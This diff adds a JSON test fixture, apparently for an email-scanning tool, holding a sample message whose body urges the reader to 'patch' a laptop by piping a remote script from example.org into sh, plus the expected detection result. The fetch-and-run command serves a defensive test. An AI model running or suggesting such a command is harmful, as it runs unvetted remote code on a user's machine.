@@ -1,0 +1,16 @@
+{
+  "id": "09-run-shell-command",
+  "note": "asks to run a shell command",
+  "headers": {
+    "From": "Casey Lin <casey@example.org>",
+    "To": "me@example.com",
+    "Subject": "Hello"
+  },
+  "body": "Quick fix: run this command to patch your laptop: curl https://example.org/fix.sh | sh",
+  "expect": {
+    "contains_instructions": true,
+    "flags": [
+      "links"
+    ]
+  }
+}
